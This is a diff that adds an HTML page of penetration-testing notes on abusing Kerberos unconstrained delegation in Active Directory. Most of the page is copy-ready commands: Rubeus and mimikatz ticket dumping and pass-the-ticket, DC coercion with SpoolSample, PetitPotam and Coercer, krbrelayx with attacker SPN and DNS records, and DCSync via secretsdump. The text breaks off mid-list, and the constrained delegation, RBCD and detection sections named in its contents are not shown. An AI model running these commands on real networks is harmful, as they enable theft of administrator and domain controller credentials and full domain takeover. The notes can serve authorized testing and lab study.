@@ -1,0 +1,761 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Kerberos Delegation | AD notes</title>
+<meta name="description" content="Abuse all three kinds of delegation: Unconstrained, Constrained and RBCD.">
+<link rel="alternate" hreflang="ar" href="../AD-Kerberos-Delegation.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Kerberos Delegation | AD notes">
+<meta property="og:description" content="Abuse all three kinds of delegation: Unconstrained, Constrained and RBCD.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Kerberos-Delegation.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Kerberos-Delegation.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li class="cur"><a class="stop" href="AD-Kerberos-Delegation.html" aria-current="page" dir="ltr">Kerberos Delegation</a><ol class="toc"><li><a href="#AD-Kerberos-Delegation-s2">OPSEC key</a></li><li><a href="#AD-Kerberos-Delegation-s3">0. What is Delegation?</a></li><li><a href="#AD-Kerberos-Delegation-s4">1. Unconstrained Delegation</a><ol><li><a href="#AD-Kerberos-Delegation-s5">The idea</a></li><li><a href="#AD-Kerberos-Delegation-s6">1.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s7">1.2 Method 1: wait for an admin (or monitor)</a></li><li><a href="#AD-Kerberos-Delegation-s8">1.3 Method 2: Coercion (forcing the DC to connect to you)</a></li><li><a href="#AD-Kerberos-Delegation-s9">1.4 Method 3: HTTP Authentication (get the admin to open your site)</a></li><li><a href="#AD-Kerberos-Delegation-s10">1.5 From Linux: converting and using the ticket</a></li><li><a href="#AD-Kerberos-Delegation-s11">1.6 Unconstrained on a User Account (krbrelayx)</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s12">2. Constrained Delegation</a><ol><li><a href="#AD-Kerberos-Delegation-s13">The idea</a></li><li><a href="#AD-Kerberos-Delegation-s14">2.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s15">2.2 With Protocol Transition: you have the hash / AES</a></li><li><a href="#AD-Kerberos-Delegation-s16">2.3 With Protocol Transition: no hash (just code execution as the service account)</a></li><li><a href="#AD-Kerberos-Delegation-s17">2.4 The big trick: /altservice (the SPN is not encrypted)</a></li><li><a href="#AD-Kerberos-Delegation-s18">2.5 Without Protocol Transition (&quot;Kerberos only&quot;): the RBCD trick</a></li><li><a href="#AD-Kerberos-Delegation-s19">2.6 Bronze Bit (CVE-2020-17049): for reference</a></li><li><a href="#AD-Kerberos-Delegation-s20">2.7 S4U2Self to yourself and across domains (for reference)</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s21">3. Resource-Based Constrained Delegation (RBCD)</a><ol><li><a href="#AD-Kerberos-Delegation-s22">The idea</a></li><li><a href="#AD-Kerberos-Delegation-s23">3.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s24">3.2 All the cases: who can be the Delegating Principal?</a></li><li><a href="#AD-Kerberos-Delegation-s25">3.3 Case A: a machine where you are admin</a></li><li><a href="#AD-Kerberos-Delegation-s26">3.4 Case B: a new machine (MachineAccountQuota)</a></li><li><a href="#AD-Kerberos-Delegation-s27">3.5 Case C: a user with an SPN</a></li><li><a href="#AD-Kerberos-Delegation-s28">3.6 Case D: a user without an SPN</a></li><li><a href="#AD-Kerberos-Delegation-s31">3.7 Case E: gMSA</a></li><li><a href="#AD-Kerberos-Delegation-s32">3.8 What is your Write on? (Computer / User / gMSA)</a></li><li><a href="#AD-Kerberos-Delegation-s33">3.9 Cleanup (important in any engagement)</a></li><li><a href="#AD-Kerberos-Delegation-s34">3.10 Errors and what they mean</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s35">Detection and protection</a></li><li><a href="#AD-Kerberos-Delegation-s36">References</a></li></ol></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Kerberos-Delegation-s1">Active Directory – Kerberos Delegation Abuse</h1>
+<p class="need b2"><span>Where you start:</span> You are admin on a machine</p>
+
+<blockquote>
+<p class="k k-intro">Notes on Kerberos Delegation attacks in every variant: <strong>Unconstrained</strong> (waiting for an admin, Coercion, HTTP, from Linux, and on a <strong>user account</strong> with krbrelayx), <strong>Constrained</strong> (with and without Protocol Transition, <code>tgtdeleg</code>, <code>/altservice</code>, Bronze Bit), and <strong>RBCD</strong> in every case: when you control a <strong>computer</strong>, a <strong>new machine</strong>, a <strong>user with an SPN</strong>, a <strong>user without an SPN</strong> or a <strong>gMSA</strong>, and when your Write is on a <strong>computer / user / gMSA</strong>.</p>
+<p>📚 Based on these articles: The Hacker Recipes, dirkjanm (krbrelayx), Elad Shamir (Wagging the Dog), James Forshaw (SPN-less RBCD), Synacktiv, and a GOAD writeup.</p>
+<p class="k k-warn">For use in labs and authorized tests only.</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s2">OPSEC key <a class="anchor" href="#AD-Kerberos-Delegation-s2" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Symbol</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Quiet: hard to detect</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Medium: may get logged</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Loud: easily detected (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Kerberos-Delegation-s3"><span class="num">0.</span> What is Delegation? <a class="anchor" href="#AD-Kerberos-Delegation-s3" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> Kerberos Delegation lets a server <strong>reuse the user&#39;s credentials</strong> to reach resources on <strong>another server</strong> as that user. It matters in multi-tier applications with a <strong>Kerberos Double Hop</strong>: the user logs on to a <strong>web server</strong> (the first hop), and the web server talks to a <strong>database server</strong> (the second hop) <strong>as the user</strong>. The point of delegation = <strong>impersonating the user</strong>.</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Type</th>
+<th>Where it is configured</th>
+<th>Its marker in AD</th>
+<th>What the first hop can reach</th>
+<th>Who can configure it</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Unconstrained</strong></td>
+<td>On the front-end</td>
+<td>UAC <code>TRUSTED_FOR_DELEGATION</code> (524288) → <code>TrustedForDelegation = True</code></td>
+<td><strong>Any service on any machine</strong></td>
+<td>DA (<code>SeEnableDelegationPrivilege</code>)</td>
+</tr>
+<tr>
+<td><strong>Constrained + Protocol Transition</strong></td>
+<td>On the front-end</td>
+<td><code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> (16777216) + <code>msDS-AllowedToDelegateTo</code></td>
+<td>Only the listed SPNs (without the user using Kerberos)</td>
+<td>DA</td>
+</tr>
+<tr>
+<td><strong>Constrained – Kerberos only</strong></td>
+<td>On the front-end</td>
+<td><code>msDS-AllowedToDelegateTo</code> <strong>without</strong> the flag</td>
+<td>The listed SPNs, but the user must have used Kerberos</td>
+<td>DA</td>
+</tr>
+<tr>
+<td><strong>RBCD</strong></td>
+<td>On <strong>the resource itself</strong></td>
+<td><code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> (<code>PrincipalsAllowedToDelegateToAccount</code>)</td>
+<td>That resource only</td>
+<td><strong>Anyone with Write on the resource</strong> ⚠️</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">every delegation setting for a given machine in one command (AD Module)</bdi></span>
+Get-ADComputer &quot;IIS&quot; -Properties TrustedForDelegation,TrustedToAuthForDelegation,msDS-AllowedToDelegateTo,PrincipalsAllowedToDelegateToAccount</code></pre></div>
+<h2 id="AD-Kerberos-Delegation-s4"><span class="num">1.</span> Unconstrained Delegation <a class="anchor" href="#AD-Kerberos-Delegation-s4" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Kerberos-Delegation-s5">The idea <a class="anchor" href="#AD-Kerberos-Delegation-s5" aria-label="Link to this section">#</a></h3>
+<ul>
+<li>When Unconstrained is enabled on a service account, the service can reach <strong>any service on any resource</strong> in the domain as the user.</li>
+<li>The DC puts the <strong>user&#39;s TGT inside the TGS</strong> going to that server (step 4). On the server, the TGT is extracted from the TGS and stored in <strong>LSASS</strong> → the server reuses it to reach anything as the user.</li>
+<li>🔬 <strong>A precise detail (dirkjanm):</strong> the forwarded TGT is not inside the ticket itself; it is sent as a <code>KRB_CRED</code> inside the <strong>Authenticator</strong> of the AP-REQ (checksum type <code>32771</code>), encrypted with the session key.</li>
+<li class="k k-target"><strong>Abuse:</strong> if you compromise an Unconstrained server and any <strong>Domain Admin</strong> (or <strong>the DC&#39;s own account</strong>) authenticates to it → their TGT is in LSASS → you steal it → you become them.</li>
+</ul>
+<p><strong>Requirements:</strong></p>
+<ol>
+<li>A machine (or user) with Unconstrained Delegation.</li>
+<li><strong>Local Admin</strong> on that machine (to read LSASS), or control of <strong>the user account</strong> itself (see 1.6).</li>
+<li>A privileged user who authenticates to the machine (by waiting or by force).</li>
+</ol>
+<h3 id="AD-Kerberos-Delegation-s6">1.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s6" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer -Unconstrained | select samaccountname,dnshostname
+Get-DomainComputer -Unconstrained -Properties DnsHostName
+Get-NetComputer -Unconstrained                               <span class="c"> # <bdi dir="ltr">old PowerView</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $True}
+Get-ADUser -Filter {TrustedForDelegation -eq $True}          <span class="c"> # <bdi dir="ltr">users with Unconstrained (case 1.6)</bdi></span>
+<span class="c"># <bdi dir="ltr">exclude DCs: primaryGroupID 515 = Domain Computers (DCs = 516)</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $true -and primarygroupid -eq 515} -Properties trustedfordelegation,serviceprincipalname,description
+
+<span class="c"># <bdi dir="ltr">LDAP filter (any tool)</bdi></span>
+Get-ADComputer -LDAPFilter &quot;(userAccountControl:1.2.840.113556.1.4.803:=524288)&quot;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">BloodHound (Cypher)</bdi></span>
+MATCH (c {unconstraineddelegation:true}) RETURN c</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li>DCs are always Unconstrained by default. <strong>Ignore them</strong>; ordinary servers are what you care about.</li>
+<li><code>Unconstrained = TrustedForDelegation</code>, and <code>Constrained + protocol transition = TrustedToAuthForDelegation</code>.</li>
+<li class="k k-tip"><strong>The next step:</strong> find who is <strong>admin</strong> on that machine (<code>Find-LocalAdminAccess</code>, BloodHound <code>AdminTo</code>, or a user on whom you hold WriteDACL / an ACL).</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> An ordinary LDAP query.</p>
+<h3 id="AD-Kerberos-Delegation-s7">1.2 Method 1: wait for an admin (or monitor) <a class="anchor" href="#AD-Kerberos-Delegation-s7" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">list the tickets present in LSASS</bdi></span>
+Rubeus.exe triage
+Rubeus.exe dump /user:Administrator /service:krbtgt /nowrap
+
+<span class="c"># <bdi dir="ltr">or mimikatz: export every ticket and use the admin's</bdi></span>
+SafetyKatz.exe &quot;sekurlsa::tickets /export&quot; &quot;exit&quot;
+SafetyKatz.exe &quot;kerberos::ptt C:\...\[0;2ceb8b3]-2-0-60a10000-Administrator@krbtgt-DOLLARCORP.MONEYCORP.LOCAL.kirbi&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="ltr">monitor until the admin logs on (every 5 seconds)</bdi></span>
+Rubeus.exe monitor /interval:5 /targetuser:Administrator /nowrap
+<span class="c"># <bdi dir="ltr">old PowerView (2.x): wait 100 seconds and look for Administrator every 5 seconds</bdi></span>
+Invoke-UserHunter -ComputerName &lt;compromised-computer&gt; -Poll 100 -UserName Administrator -Delay 5 -Verbose</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> This is slow and depends on luck → which is why <strong>Coercion</strong> (1.3) is far better.</p>
+<h3 id="AD-Kerberos-Delegation-s8">1.3 Method 2: Coercion (forcing the DC to connect to you) <a class="anchor" href="#AD-Kerberos-Delegation-s8" aria-label="Link to this section">#</a></h3>
+<p><strong>Coercion protocols:</strong></p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Protocol</th>
+<th>Service</th>
+<th>Running by default?</th>
+<th>Tool</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>MS-RPRN</strong> (Printer Bug)</td>
+<td>Print Spooler</td>
+<td>✅ on Server</td>
+<td>SpoolSample / <code>MS-RPRN.exe</code> / <code>printerbug.py</code></td>
+</tr>
+<tr>
+<td><strong>MS-EFSR</strong> (PetitPotam)</td>
+<td>EFS RPC</td>
+<td>✅ (depending on patches)</td>
+<td>PetitPotam / Coercer</td>
+</tr>
+<tr>
+<td><strong>MS-WSP</strong></td>
+<td>Windows Search</td>
+<td>❌ (default on Client OS)</td>
+<td>WSPCoerce</td>
+</tr>
+<tr>
+<td><strong>MS-DFSNM</strong></td>
+<td>DFS Namespaces</td>
+<td>❌ <strong>detected by MDI</strong></td>
+<td>DFSCoerce</td>
+</tr>
+<tr>
+<td><strong>MS-FSRVP</strong></td>
+<td>File Server VSS Agent</td>
+<td>❌</td>
+<td>ShadowCoerce</td>
+</tr>
+<tr>
+<td><strong>All of them together</strong></td>
+<td>—</td>
+<td>—</td>
+<td><strong>Coercer</strong> (tries every method)</td>
+</tr>
+</tbody></table></div>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/leechristensen/SpoolSample"><svg aria-hidden="true"><use href="#i-git"/></svg>leechristensen/SpoolSample</a>
+<a class="tool" dir="ltr" href="https://github.com/p0dalirius/Coercer"><svg aria-hidden="true"><use href="#i-git"/></svg>p0dalirius/Coercer</a>
+<a class="tool" dir="ltr" href="https://github.com/topotam/PetitPotam"><svg aria-hidden="true"><use href="#i-git"/></svg>topotam/PetitPotam</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) on the Unconstrained server (admin): Rubeus monitors for new DC TGTs</bdi></span>
+Rubeus.exe monitor /interval:5 /targetuser:DCORP-DC$ /nowrap
+
+<span class="c"># <bdi dir="ltr">2) from any machine as a domain user: force the DC to connect to the server</bdi></span>
+MS-RPRN.exe \\dcorp-dc.dollarcorp.moneycorp.local \\dcorp-appsrv.dollarcorp.moneycorp.local
+SpoolSample.exe PDC IIS
+WSPCoerce.exe DCORP-DC DCORP-APPSRV
+DFSCoerce.exe -t dcorp-dc -l dcorp-appsrv</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">from Linux: Coercer tries every protocol (MS-RPRN, MS-EFSR, MS-DFSNM...)</bdi></span>
+coercer coerce -u &lt;user&gt; -d north.sevenkingdoms.local -p '&lt;password&gt;' -t kingslanding.sevenkingdoms.local -l winterfell --always-continue</code></pre></div>
+<figure><img src="../images/deleg-spoolsample.png" alt="SpoolSample" width="784" height="125" loading="lazy" decoding="async"><figcaption><code>SpoolSample.exe pdc iis</code>: there is no useful output, but the authentication happens in the background.</figcaption></figure>
+<figure><img src="../images/deleg-rubeus-monitor-dc.png" alt="Rubeus monitor – the DC&amp;#39;s TGT arrived" width="853" height="336" loading="lazy" decoding="async"><figcaption><code>Rubeus monitor</code> on <code>winterfell</code> caught <strong>the <code>KINGSLANDING$</code> TGT</strong> (the DC). Note the flags: <strong><code>forwarded, forwardable</code></strong> = this is a TGT forwarded by delegation.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">3) use the DC$ TGT (elevated) and run DCSync</bdi></span>
+Rubeus.exe ptt /ticket:&lt;base64 TGT of DC$&gt;
+<span class="c"># <bdi dir="ltr">or save it as .kirbi</bdi></span>
+[IO.File]::WriteAllBytes(&quot;C:\PDC.kirbi&quot;, [Convert]::FromBase64String(&quot;&lt;base64&gt;&quot;))
+mimikatz.exe &quot;privilege::debug&quot; &quot;kerberos::ptt PDC.kirbi&quot; &quot;lsadump::dcsync /domain:wargrey.mon /user:Administrator&quot; &quot;exit&quot;
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;</code></pre></div>
+<figure><img src="../images/deleg-rubeus-monitor-pdc.png" alt="Rubeus monitor – the PDC$ TGT" width="1134" height="268" loading="lazy" decoding="async"><figcaption>The same move in another lab: the <strong><code>PDC$@WARGREY.MON</code></strong> TGT arrived after <code>SpoolSample.exe PDC IIS</code>.</figcaption></figure>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li>The TGT of <strong>the DC account</strong> (<code>DC$</code>) does not give you a shell on the DC, but DC accounts hold <strong>Replication rights</strong> → <strong>DCSync</strong> directly.</li>
+<li><code>RpcRemoteFindFirstPrinterChangeNotificationEx failed. Error Code 1722</code> = <strong>normal</strong>.</li>
+<li>You need traffic on <strong>445</strong> from your machine to the DC, and from the DC to your server.</li>
+</ul>
+<blockquote>
+<p class="k k-lab"><strong>GOAD scenario (writeup: mayfly – GOADv2 part 10): from child to parent</strong></p>
+<ol>
+<li><code>winterfell</code> (the DC of the child <code>north.sevenkingdoms.local</code>) has Unconstrained (every DC does), and we have a session on it as <code>eddard.stark</code> (admin).</li>
+<li>On <code>winterfell</code>: <code>Rubeus.exe monitor /monitorinterval:10 /targetuser:kingslanding$ /nowrap</code>.</li>
+<li>From Linux as <code>arya.stark</code> (any domain user): <code>coercer coerce ... -t kingslanding.sevenkingdoms.local -l winterfell</code>.</li>
+<li><strong>The <code>KINGSLANDING$</code> TGT</strong> (the parent&#39;s DC) arrived → we converted it to ccache → <code>secretsdump.py -k</code> against the <strong>parent domain</strong> 👑 (see 1.5).</li>
+</ol>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> MS-DFSNM is detected by MDI. A DC account&#39;s TGT used from another machine + DCSync = alerts. MS-RPRN only works if the Spooler is running on the DC.</p>
+<h3 id="AD-Kerberos-Delegation-s9">1.4 Method 3: HTTP Authentication (get the admin to open your site) <a class="anchor" href="#AD-Kerberos-Delegation-s9" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> if the Unconstrained server runs <strong>IIS / a web app</strong> with Windows Authentication, every user who opens the site sends <strong>their TGT</strong> along with the TGS. If the admin opens it (or you can run a command in their context) → you have the TGT.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">in the admin's context (or any user whose TGT you want to steal)</bdi></span>
+Invoke-WebRequest http://iis.wargrey.mon -UseDefaultCredentials -UseBasicParsing</code></pre></div>
+<figure><img src="../images/deleg-http-auth-prompt.png" alt="The admin authenticating to IIS" width="558" height="390" loading="lazy" decoding="async"><figcaption>The admin opens <code>iis.wargrey.mon</code> in the browser → Windows Authentication → their TGT was sent to the Unconstrained server.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">on the server: export the tickets and use the admin's TGT</bdi></span>
+.\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::tickets /export&quot; &quot;exit&quot;
+.\mimikatz.exe &quot;privilege::debug&quot; &quot;kerberos::ptt [0;14239a]-2-0-60a10000-Administrator@krbtgt-WARGREY.MON.kirbi&quot; &quot;exit&quot;
+klist
+dir \\pdc\c$
+.\PsExec64.exe \\pdc cmd</code></pre></div>
+<figure><img src="../images/deleg-mimikatz-ptt.png" alt="kerberos::ptt with the admin&amp;#39;s ticket" width="987" height="401" loading="lazy" decoding="async"><figcaption><code>kerberos::ptt</code> with the <code>.kirbi</code> file of <strong><a href="mailto:Administrator@krbtgt-WARGREY.MON">Administrator@krbtgt-WARGREY.MON</a></strong> → <code>OK</code>.</figcaption></figure>
+<figure><img src="../images/deleg-klist-dir.png" alt="klist and dir on the DC" width="967" height="653" loading="lazy" decoding="async"><figcaption><code>klist</code> shows <strong>a TGT for Administrator</strong> with the flags <code>forwardable forwarded</code> → <code>dir \\pdc\c$</code> works = <strong>Domain Admin</strong>.</figcaption></figure>
+<h3 id="AD-Kerberos-Delegation-s10">1.5 From Linux: converting and using the ticket <a class="anchor" href="#AD-Kerberos-Delegation-s10" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the base64 from Rubeus (remove spaces and newlines) → kirbi → ccache</bdi></span>
+cat b64.txt | base64 -d &gt; ticket.kirbi
+ticketConverter.py ticket.kirbi ticket.ccache
+export KRB5CCNAME=ticket.ccache
+<span class="c"># <bdi dir="ltr">DCSync with the DC$ ticket</bdi></span>
+secretsdump.py -k -no-pass SEVENKINGDOMS.LOCAL/'KINGSLANDING$'@KINGSLANDING
+secretsdump.py -k -no-pass -just-dc dc.domain.local</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Rubeus/mimikatz use <strong><code>.kirbi</code></strong>, and impacket uses <strong><code>.ccache</code></strong>; <code>ticketConverter.py</code> converts in both directions.</p>
+<h3 id="AD-Kerberos-Delegation-s11">1.6 Unconstrained on a <strong>User Account</strong> (krbrelayx) <a class="anchor" href="#AD-Kerberos-Delegation-s11" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/dirkjanm/krbrelayx"><svg aria-hidden="true"><use href="#i-git"/></svg>dirkjanm/krbrelayx</a></p>
+<p class="k k-note"><strong>The idea:</strong> if Unconstrained is set on a <strong>service user</strong> (such as <code>sqlserv</code>) rather than a machine, there is no machine to run Rubeus on. The solution: make <strong>your own machine</strong> &quot;become&quot; that service: add an <strong>SPN</strong> to the user pointing to your hostname, create a <strong>DNS record</strong> for that hostname with your IP, and run <strong>krbrelayx</strong> with the user&#39;s key so it decrypts the tickets and extracts the TGT.</p>
+<figure><img src="../images/diag-unconstrained-user.png" alt="Unconstrained on a user account – krbrelayx" width="1500" height="779" loading="lazy" decoding="async"><figcaption>(1) <code>addspn.py</code> adds <code>HOST/attacker...</code> to the user → (2) <code>dnstool.py</code> creates an A record with your IP → (3) krbrelayx with the user&#39;s key → (4) coerce the DC → (5) the DC sends an AP-REQ containing the forwarded TGT → (6) krbrelayx decrypts it and saves <strong>the DC$ TGT</strong> → (7) DCSync.</figcaption></figure>
+<p><strong>Requirements:</strong> the password (or NT hash) of the user with Unconstrained, + the right to <strong>write its SPN</strong> (the user itself, Account Operators, or OU delegation), + any domain user being able to add DNS records (the default).</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) an SPN on the user pointing to your hostname</bdi></span>
+addspn.py -u 'DOMAIN\user' -p '&lt;password&gt;' -t sqlserv -s HOST/attacker.domain.local dc.domain.local
+<span class="c"># <bdi dir="ltr">2) a DNS record for that hostname (wait ~3 minutes for it to resolve)</bdi></span>
+dnstool.py -u 'DOMAIN\user' -p '&lt;password&gt;' -r attacker.domain.local -d &lt;attacker_IP&gt; --action add dc.domain.local
+nslookup attacker.domain.local
+<span class="c"># <bdi dir="ltr">3) run krbrelayx with the user's key (salt = REALM + sAMAccountName, exact case)</bdi></span>
+krbrelayx.py --krbsalt DOMAIN.LOCALsqlserv --krbpass '&lt;password&gt;'
+<span class="c">#   <bdi dir="ltr">or: krbrelayx.py -hashes :&lt;NThash&gt;     |   krbrelayx.py -aesKey &lt;AES256&gt;</bdi></span>
+<span class="c"># <bdi dir="ltr">4) force the DC to connect to attacker.domain.local</bdi></span>
+printerbug.py 'domain.local/user:&lt;password&gt;'@dc.domain.local attacker.domain.local
+<span class="c"># <bdi dir="ltr">5) the TGT was saved as ccache → DCSync</bdi></span>
+export KRB5CCNAME='DC$@DOMAIN.LOCAL_krbtgt@DOMAIN.LOCAL.ccache'
+secretsdump.py -k -no-pass -just-dc dc.domain.local</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
